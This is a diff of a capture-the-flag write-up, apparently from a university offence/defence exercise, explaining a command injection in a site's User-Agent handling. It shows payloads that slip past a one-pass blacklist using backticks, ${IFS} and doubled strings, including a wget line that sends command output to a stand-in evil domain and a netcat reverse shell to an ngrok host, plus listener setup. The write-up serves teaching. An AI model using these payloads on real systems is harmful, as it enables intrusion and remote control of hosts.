@@ -48,10 +48,10 @@ Inside the `admin.php` page can be found some hints that should lead the attacke
 The code sanitize the `User-Agent` with the use of a blacklist, but there are some characters that are still allowed, most importantly `` ` ``, `/`, `$` and `;`.
 Also some commands are blacklisted, but this filtering is just a one time sanitization (e.g. things like `netnetcatcat` are allowed, even if `netcat` is not, resulting right in the string `netcat`).
 
-An example of exploitation of this rce can be found in our [`exploit_rce` file](https://github.com/Claudiocli/CyberOffence-Defence2022/blob/main/website/exploit_rce), that is
+An example of exploitation of this RCE can be:
 ```
 `wget${IFS}https://EVILDOMAIN.COM/$(id)`
-`netcacatt${IFS}-e${IFS}/bin/bash${IFS}2.tcp.ngrok.io${IFS}19163`
+`netcacatt${IFS}-e${IFS}/bin/bash${IFS}0.tcp.ngrok.io${IFS}12345`
 ```
 It's visible how in this example it is taken advantage of the one time sanitization and the allowed `` ` ``, in combination with the `$`, which is used to recall the `IFS`, the Internal Field Separator variable, used to bypass the space sanitization.
 Understood this, it's relatively easy to setup a reverse shell with ngrok (with the command `./ngrok tcp 22`) and netcat (with the command `sudo nc -nlvp 22`) and so, completing the challenge by retrieving the flag in the path:
